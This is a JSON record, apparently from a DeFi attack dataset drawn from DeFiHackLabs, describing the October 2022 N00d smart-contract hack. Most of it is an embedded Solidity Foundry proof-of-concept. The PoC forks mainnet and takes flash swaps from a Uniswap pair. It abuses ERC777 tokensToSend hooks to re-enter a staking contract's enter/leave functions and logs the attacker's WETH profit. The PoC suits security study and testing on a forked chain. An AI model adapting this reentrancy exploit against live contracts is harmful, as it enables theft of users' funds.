@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20221001_n00d",
+  "slug": "n00d_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "N00d",
+  "attack_date": "2022-10-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "N00d - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// Analysis\n// https://twitter.com/BlockSecTeam/status/1584959295829180416\n// https://twitter.com/AnciliaInc/status/1584955717877784576\n// TX\n// https://etherscan.io/tx/0x8037b3dc0bf9d5d396c10506824096afb8125ea96ada011d35faa89fa3893aea\n\ninterface sushiBar {\n    function enter(\n        uint256\n    ) external;\n    function leave(\n        uint256\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC777 n00d = IERC777(0x2321537fd8EF4644BacDCEec54E5F35bf44311fA);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x5476DB8B72337d44A6724277083b1a927c82a389);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IERC20 Xn00d = IERC20(0x3561081260186E69369E6C32F280836554292E08);\n    sushiBar Bar = sushiBar(0x3561081260186E69369E6C32F280836554292E08);\n    ERC1820Registry registry = ERC1820Registry(0x1820a4B7618BdE71Dce8cdc73aAB6C95905faD24);\n    uint256 i;\n    uint256 enterAmount = 0;\n    uint256 n00dReserve;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 15_826_379);\n    }\n\n    function testExploit() public {\n        registry.setInterfaceImplementer(\n            address(this), bytes32(0x29ddb589b1fb5fc7cf394961c1adf5f8c6454761adf795e67fe149f658abe895), address(this)\n        );\n        n00d.approve(address(Bar), type(uint256).max);\n        // The swap is performed 4 times.\n        int256 j;\n        for (j = 1; j < 5; j++) {\n            (n00dReserve,,) = Pair.getReserves();\n            Pair.swap(n00dReserve - 1e18, 0, address(this), new bytes(1));\n        }\n        // Now all funds can be swapped back to WETH.\n        (n00dReserve,,) = Pair.getReserves();\n        Pair.swap(n00dReserve - 1e18, 0, address(this), new bytes(1));\n        uint256 amountIn = n00d.balanceOf(address(this));\n        (uint256 n00dR, uint256 WETHR,) = Pair.getReserves();\n        uint256 amountOut = amountIn * 997 * WETHR / (amountIn * 997 + n00dR * 1000);\n        n00d.transfer(address(Pair), amountIn);\n        Pair.swap(0, amountOut, address(this), \"\");\n\n        emit log_named_decimal_uint(\"Attacker WETH profit after exploit\", WETH.balanceOf(address(this)), 18);\n    }\n\n    function uniswapV2Call(address sender, uint256 amount0, uint256 amount1, bytes calldata data) public {\n        // Resetting count to 0 so we perform re-entry twice each time we swap/loan.\n        i = 0;\n        enterAmount = n00d.balanceOf(address(this)) / 5;\n        Bar.enter(enterAmount);\n        Bar.leave(Xn00d.balanceOf(address(this)));\n        n00d.transfer(address(Pair), n00dReserve * 1000 / 997 + 1000);\n    }\n\n    function tokensToSend(\n        address operator,\n        address from,\n        address to,\n        uint256 amount,\n        bytes calldata userData,\n        bytes calldata operatorData\n    ) external {\n        if (to == address(Bar) && i < 2) {\n            i++;\n            Bar.enter(enterAmount);\n        }\n    }\n\n    function tokensReceived(\n        address operator,\n        address from,\n        address to,\n        uint256 amount,\n        bytes calldata userData,\n        bytes calldata operatorData\n    ) external {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-10/N00d_exp.sol",
+    "is_unlisted": true
+  }
+}
